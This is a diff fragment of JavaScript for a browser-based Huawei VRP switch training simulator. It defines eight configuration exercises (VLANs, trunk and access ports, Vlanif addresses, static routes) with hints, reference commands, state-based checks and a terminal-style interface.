+      test: function () { return D.sysname === "SW1" && D.saved === true; }
+    },
+    {
+      id: "t2", t: "批量建 VLAN 10 / 20",
+      brief: "建 VLAN 10 与 VLAN 20（一条 <code>vlan batch</code> 更省事）。",
+      hint: "系统视图下 vlan batch 10 20。",
+      answer: "system-view\nvlan batch 10 20",
+      test: function () { return !!D.vlans["10"] && !!D.vlans["20"]; }
+    },
+    {
+      id: "t3", t: "Access 口划进 VLAN",
+      brief: "GE0/0/1 设为 access 并划入 VLAN 10；GE0/0/2 设为 access 并划入 VLAN 20。",
+      hint: "interface GigabitEthernet0/0/1 → port link-type access → port default vlan 10。",
+      answer: "interface GigabitEthernet0/0/1\nport link-type access\nport default vlan 10\nquit\ninterface GigabitEthernet0/0/2\nport link-type access\nport default vlan 20",
+      test: function () {
+        var a = D.ifs["GigabitEthernet0/0/1"], b = D.ifs["GigabitEthernet0/0/2"];
+        return a.link === "access" && a.pvid === 10 && !a.shut && b.link === "access" && b.pvid === 20 && !b.shut;
+      }
+    },
+    {
+      id: "t4", t: "Trunk 口放通 VLAN",
+      brief: "GE0/0/3 设为 trunk，并放通 VLAN 10 和 VLAN 20（上联口用）。",
+      hint: "port link-type trunk → port trunk allow-pass vlan 10 20。",
+      answer: "interface GigabitEthernet0/0/3\nport link-type trunk\nport trunk allow-pass vlan 10 20",
+      test: function () {
+        var f = D.ifs["GigabitEthernet0/0/3"];
+        return f.link === "trunk" && f.allow.indexOf(10) > -1 && f.allow.indexOf(20) > -1 && !f.shut;
+      }
+    },
+    {
+      id: "t5", t: "Vlanif 配网关地址",
+      brief: "Vlanif10 配 <code>192.168.10.1/24</code>，Vlanif20 配 <code>192.168.20.1/24</code>，两个都得是 up。",
+      hint: "interface Vlanif10 → ip address 192.168.10.1 24。Vlanif 要 up，先得有属于该 VLAN 的端口 up。",
+      answer: "interface Vlanif10\nip address 192.168.10.1 255.255.255.0\nquit\ninterface Vlanif20\nip address 192.168.20.1 255.255.255.0",
+      test: function () {
+        var a = D.ifs["Vlanif10"], b = D.ifs["Vlanif20"];
+        return !!a && !!b && a.ip === "192.168.10.1" && a.mask === 24 && vlanifUp("Vlanif10") &&
+          b.ip === "192.168.20.1" && b.mask === 24 && vlanifUp("Vlanif20");
+      }
+    },
+    {
+      id: "t6", t: "默认路由",
+      brief: "加一条默认路由，下一跳 <code>192.168.10.254</code>。加完 <code>display ip routing-table</code> 看一眼。",
+      hint: "ip route-static 0.0.0.0 0.0.0.0 192.168.10.254。",
+      answer: "ip route-static 0.0.0.0 0.0.0.0 192.168.10.254\ndisplay ip routing-table",
+      test: function () {
+        return D.routes.some(function (r) { return r.dst === "0.0.0.0" && r.mask === "0.0.0.0" && r.nh === "192.168.10.254"; });
+      }
+    },
+    {
+      id: "t7", t: "明细路由 + 接口描述",
+      brief: "加明细路由 <code>172.16.0.0/16</code> 下一跳 <code>192.168.20.254</code>；再给 GE0/0/4 加描述 <code>to-PC</code>。",
+      hint: "ip route-static 172.16.0.0 255.255.0.0 192.168.20.254；接口视图 description to-PC。",
+      answer: "ip route-static 172.16.0.0 255.255.0.0 192.168.20.254\ninterface GigabitEthernet0/0/4\ndescription to-PC",
+      test: function () {
+        var okR = D.routes.some(function (r) { return r.dst === "172.16.0.0" && r.mask === "255.255.0.0" && r.nh === "192.168.20.254"; });
+        return okR && D.ifs["GigabitEthernet0/0/4"].desc === "to-PC";
+      }
+    },
+    {
+      id: "t8", t: "综合：加一个 VLAN 全链路",
+      brief: "新建 VLAN 30；GE0/0/4 划入 VLAN 30（access）；GE0/0/3 的 trunk 再放通 30；Vlanif30 配 <code>192.168.30.1/24</code>；加路由 <code>10.0.0.0/8</code> 下一跳 <code>192.168.30.254</code>。",
+      hint: "一关串起建 VLAN、接入口、trunk、三层接口、静态路由五件事。",
+      answer: "vlan batch 30\ninterface GigabitEthernet0/0/4\nport link-type access\nport default vlan 30\nquit\ninterface GigabitEthernet0/0/3\nport trunk allow-pass vlan 30\nquit\ninterface Vlanif30\nip address 192.168.30.1 255.255.255.0\nquit\nip route-static 10.0.0.0 255.0.0.0 192.168.30.254",
+      test: function () {
+        var f4 = D.ifs["GigabitEthernet0/0/4"], f3 = D.ifs["GigabitEthernet0/0/3"], v30 = D.ifs["Vlanif30"];
+        return !!D.vlans["30"] && f4.link === "access" && f4.pvid === 30 &&
+          f3.allow.indexOf(30) > -1 && !!v30 && v30.ip === "192.168.30.1" && v30.mask === 24 && vlanifUp("Vlanif30") &&
+          D.routes.some(function (r) { return r.dst === "10.0.0.0" && r.mask === "255.0.0.0" && r.nh === "192.168.30.254"; });
+      }
+    }
+  ];
+
+  /* ---------------- 渲染 ---------------- */
+  function term() { return document.getElementById("vrTerm"); }
+
+  function push(line, cls) {
+    var t = term();
+    if (!t) return;
+    var d = document.createElement("div");
+    d.className = cls || "";
+    d.innerHTML = line;
+    t.appendChild(d);
+    while (t.children.length > TERM_MAX) t.removeChild(t.firstChild);
+    t.scrollTop = t.scrollHeight;
+  }
+
+  function renderList() {
+    var host = document.getElementById("vrList");
+    if (!host) return;
+    host.innerHTML = TASKS.map(function (tk, i) {
+      return '<div class="lt-item' + (i === cur ? " on" : "") + (done[tk.id] ? " done" : "") +
+        '" data-vt="' + i + '"><span class="lt-dot">✓</span><span class="lt-n">' +
+        (i + 1 < 10 ? "0" : "") + (i + 1) + '</span><span class="lt-t">' + escF(tk.t) + "</span></div>";
+    }).join("");
+    var p = document.getElementById("vrProg");
+    if (p) p.textContent = Object.keys(done).filter(function (k) { return done[k]; }).length + " / " + TASKS.length;
+    var box = document.getElementById("vrList");
+    if (box && !box._bound) {
+      box._bound = true;
+      box.addEventListener("click", function (e) {
+        var it = e.target.closest ? e.target.closest("[data-vt]") : null;
+        if (!it) return;
+        cur = parseInt(it.getAttribute("data-vt"), 10) || 0;
+        renderList(); renderBrief();
+        var inp = document.getElementById("vrCmd");
+        if (inp) inp.focus();
+      });
+    }
+  }
+
+  function renderBrief() {
+    var box = document.getElementById("vrBrief");
+    if (!box) return;
+    var tk = TASKS[cur];
+    if (!tk) { box.innerHTML = ""; return; }
+    box.innerHTML = '<div class="lb-ti">第 ' + (cur + 1) + " 关 · " + escF(tk.t) +
+      (done[tk.id] ? ' <span style="color:var(--brand);font-size:12px">已通过</span>' : "") + "</div>" +
+      "<div>" + tk.brief + "</div>" +
+      '<div class="lb-row"><button class="lb-btn" id="vrHint">给点提示</button>' +
+      '<button class="lb-btn" id="vrCfg">看当前配置</button>' +
+      '<button class="lb-btn" id="vrReset">重置设备</button></div>' +
+      '<div class="lb-ans" id="vrAns">参考命令：<pre style="margin:6px 0 0;white-space:pre-wrap">' + escF(tk.answer) + "</pre></div>";
+    var h = document.getElementById("vrHint"), a = document.getElementById("vrAns");
+    if (h) h.addEventListener("click", function () {
+      a.classList.add("show");
+      push('<span class="lb-tip">提示：' + escF(tk.hint) + "</span>", "lb-tip");
+    });
+    var c = document.getElementById("vrCfg");
+    if (c) c.addEventListener("click", function () { run("display current-configuration"); });
+    var r = document.getElementById("vrReset");
+    if (r) r.addEventListener("click", function () {
+      if (!confirm("把 VRP 设备恢复出厂（不动已通关记录）？")) return;
+      var keep = done;
+      D = blankDev();
+      done = keep;
+      saveState();
+      var t = term(); if (t) t.innerHTML = "";
+      banner();
+      push('<span class="lb-tip">设备已恢复出厂配置。</span>', "lb-tip");
+      var wh = document.getElementById("vrWhere");
+      if (wh) wh.textContent = promptStr();
+    });
+  }
+
+  function markDone(tk) {
+    if (done[tk.id]) return;
+    done[tk.id] = true;
+    saveState();
+    push('<span class="lb-ok">✓ 第 ' + (cur + 1) + " 关通过：" + escF(tk.t) + "</span>", "lb-ok");
+    renderList(); renderBrief(); bootPlat();
+    var next = -1;
+    for (var i = cur + 1; i < TASKS.length; i++) if (!done[TASKS[i].id]) { next = i; break; }
+    if (next < 0) for (var j = 0; j < TASKS.length; j++) if (!done[TASKS[j].id]) { next = j; break; }
+    if (next > -1) {
+      setTimeout(function () {
+        cur = next; renderList(); renderBrief();
+        push('<span class="lb-dim">下一关：' + escF(TASKS[next].t) + "</span>", "lb-dim");
+      }, 900);
+    } else {
+      push('<span class="lb-ok">VRP 8 关全过。判分看的是设备状态，不是命令文本：改错会判不过。</span>', "lb-ok");
+    }
+  }
+
+  function bootPlat() {
+    try { if (window.__LD_PLAT_REFRESH) window.__LD_PLAT_REFRESH(); } catch (e) {}
+  }
+
+  function run(line) {
+    var t = term();
+    if (!t) return;
+    var raw = String(line || "");
+    if (!raw.trim()) return;
+    push('<span class="lb-cmd"><span class="ps">' + escF(promptStr()) + "</span> " + escF(raw) + "</span>", "lb-cmd");
+
+    /* save / reset 的 Y/N 确认 */
+    if (D.pendingSave) {
+      D.pendingSave = false;
+      if (/^y/i.test(raw.trim())) {
+        D.saved = true; saveState();
+        push('<span class="lb-out">Info: The configuration is written to the device successfully.</span>', "lb-out");
+      } else {
+        push('<span class="lb-out">Info: Save cancelled.</span>', "lb-out");
+      }
+      judgeAll(raw, "");
+      return;
+    }
+    if (D.pendingReset) {
+      D.pendingReset = false;
+      if (/^y/i.test(raw.trim())) {
+        D = blankDev(); saveState();
+        push('<span class="lb-out">Info: Configuration reset to default.</span>', "lb-out");
+        var wh2 = document.getElementById("vrWhere"); if (wh2) wh2.textContent = promptStr();
+      }
+      return;
+    }
+
+    var tokens = raw.trim().split(/\s+/);
+    handle(tokens);
+    if (ERR) push('<span class="lb-err">' + escF(ERR) + "</span>", "lb-err");
+    if (OUT) push('<span class="lb-out">' + escF(OUT) + "</span>", "lb-out");
+    if (!ERR) {
+      D.hist = D.hist || [];
+      D.hist.push(raw.trim());
+      if (D.hist.length > 100) D.hist.shift();
+      saveState();
+    }
+    var wh = document.getElementById("vrWhere");
+    if (wh) wh.textContent = promptStr();
+    judgeAll(raw, OUT);
+  }
+
+  function judgeAll(cmd, o) {
+    var hit = -1;
+    TASKS.forEach(function (x, i) {
+      if (done[x.id] || hit > -1) return;
+      var ok = false;
+      try { ok = !!x.test(); } catch (e) {}
+      if (ok) hit = i;
+    });
+    if (hit > -1) { cur = hit; markDone(TASKS[hit]); }
+  }
+
+  /* Tab 补全：按视图给候选，唯一则补全，多个则列出 */
+  var CAND = {
+    user: ["system-view", "display", "ping", "save", "quit", "reset"],
+    system: ["sysname", "vlan", "interface", "ip route-static", "display", "undo", "quit", "return", "save"],
+    eth: ["port link-type", "port default vlan", "port trunk allow-pass vlan", "port trunk pvid vlan",
+      "description", "shutdown", "undo", "display", "quit", "return"],
+    vlanif: ["ip address", "description", "shutdown", "undo", "display", "quit", "return"]
+  };
+  function cands() {
+    if (D.view === "user") return CAND.user;
+    if (D.view === "system") return CAND.system;
+    var f = D.ifs[D.ctx] || {};
+    return f.kind === "vlanif" || f.kind === "loop" ? CAND.vlanif : CAND.eth;
+  }
+  function complete(input) {
+    var v = input.value;
+    var m = v.match(/^(.*\s)?([^\s]*)$/);
+    var head = m[1] || "", w = m[2] || "";
+    if (!w) return;
+    var list = cands().filter(function (c) { return c.toLowerCase().indexOf(w.toLowerCase()) === 0; });
+    if (!list.length) return;
+    if (list.length === 1) input.value = head + list[0] + " ";
+    else push('<span class="lb-out">' + escF(list.join("   ")) + "</span>", "lb-out");
+  }
+
+  function banner() {
+    push('<span class="lb-dim">VRP v0.1 · 华为 S5700 交换机模拟（不连真机）：视图、命令缩写、错误提示都按 VRP 来。</span>', "lb-dim");
+    push('<span class="lb-tip">第 1 关：system-view → sysname SW1 → quit → save → y。输入 ? 看当前视图可用命令。</span>', "lb-tip");
+    push('<span class="lb-dim">当前：' + escF(promptStr()) + "</span>", "lb-dim");
+  }
+
+  function mount() {
+    var host = document.getElementById("labVrp");
+    if (!host || host._built) return;
+    host._built = true;
+    host.innerHTML =
+      '<div class="labwrap"><aside class="labtasks">' +
+      '<div class="lt-h"><span>VRP 关卡</span><b id="vrProg">0 / 8</b></div><div id="vrList"></div>' +
+      '<div class="lt-h" style="border-top:1px solid var(--line);border-bottom:0;color:var(--mute);font-size:11.5px">' +
+      "<span>点关卡看要求</span><span>Tab 补全</span></div></aside>" +
+      '<div><div class="labbay"><div class="lb-h"><span class="dots"><i></i><i></i><i></i></span>' +
+      '<span class="lb-t">VRP · <b id="vrWhere">&lt;Huawei&gt;</b></span>' +
+      '<span class="lb-r"><button id="vrHelp">?</button><button id="vrClear">clear</button>' +
+      '<button id="vrCfgTop">display current-configuration</button></span></div>' +
+      '<div class="labterm" id="vrTerm"></div>' +
+      '<form class="labin" id="vrForm" autocomplete="off"><span class="ps">&gt;</span>' +
+      '<input id="vrCmd" placeholder="system-view 开始（Tab 补全，↑↓ 调历史）" spellcheck="false"></form></div>' +
+      '<div class="labbrief" id="vrBrief"></div></div></div>';
+
+    var form = document.getElementById("vrForm");
+    var inp = document.getElementById("vrCmd");
+    banner();
+    form.addEventListener("submit", function (e) {
+      e.preventDefault();
+      var v = inp.value;
+      inp.value = "";
+      if (v.trim()) run(v);
+      inp.focus();
+    });
+    inp.addEventListener("keydown", function (e) {
+      if (e.key === "ArrowUp") {
+        e.preventDefault();
+        if (!D.hist || !D.hist.length) return;
+        var hi = (inp._hi === undefined ? D.hist.length : inp._hi);
+        hi = Math.max(0, hi - 1);
+        inp._hi = hi;
+        inp.value = D.hist[hi] || "";
+      } else if (e.key === "ArrowDown") {
+        e.preventDefault();
+        var h2 = (inp._hi === undefined ? D.hist.length : inp._hi);
+        h2 = Math.min(D.hist.length, h2 + 1);
+        inp._hi = h2;
+        inp.value = D.hist[h2] || "";
+      } else if (e.key === "Tab") {
+        e.preventDefault();
+        complete(inp);
+      } else {
+        inp._hi = undefined;
+      }
+    });
+    var hb = document.getElementById("vrHelp");
+    if (hb) hb.addEventListener("click", function () {
+      push('<span class="lb-out">' + escF(cands().join("   ")) + "</span>", "lb-out");
+    });
+    var cb = document.getElementById("vrClear");
+    if (cb) cb.addEventListener("click", function () { var t = term(); if (t) t.innerHTML = ""; banner(); });
+    var ct = document.getElementById("vrCfgTop");
+    if (ct) ct.addEventListener("click", function () { run("display current-configuration"); });
+
+    renderList(); renderBrief();
+  }
+
+  /* 模式切换：Linux / VRP */
+  function switchMode(mode) {
+    var lin = document.getElementById("labLinux");
+    var vrp = document.getElementById("labVrp");
+    if (!lin || !vrp) return;
+    if (mode === "vrp") { mount(); lin.hidden = true; vrp.hidden = false; }
+    else { lin.hidden = false; vrp.hidden = true; }
+    document.querySelectorAll("#labModes button").forEach(function (b) {
+      b.classList.toggle("on", b.getAttribute("data-lm") === mode);
+    });
+    try { localStorage.setItem("ld.labmode", mode); } catch (e) {}
+  }
+
+  function init() {
+    loadState();
+    var bar = document.getElementById("labModes");
+    if (!bar) return;
+    bar.addEventListener("click", function (e) {
+      var b = e.target.closest ? e.target.closest("[data-lm]") : null;
+      if (!b) return;
+      var m = b.getAttribute("data-lm");
+      /* 第三格不是面板，是去资料库里那套 WPS 二级菜单定位练习 */
+      if (m === "wps") {
+        var drill = document.getElementById("w2Drill");
+        if (drill) {
+          if (location.hash !== "#wps2") location.hash = "#wps2";
+          drill.scrollIntoView({ block: "center" });
+          drill.classList.add("hl");
+          setTimeout(function () { drill.classList.remove("hl"); }, 1600);
+        }
+        return;
+      }
+      switchMode(m);
+    });
+    var last = "linux";
+    try { last = localStorage.getItem("ld.labmode") || "linux"; } catch (e) {}
+    switchMode(last);
+  }
+
+  window.__LD_VRP = { run: run, dev: function () { return D; }, tasks: TASKS, done: function () { return done; } };
+  if (document.readyState === "loading") document.addEventListener("DOMContentLoaded", init);
+  else init();
+})();
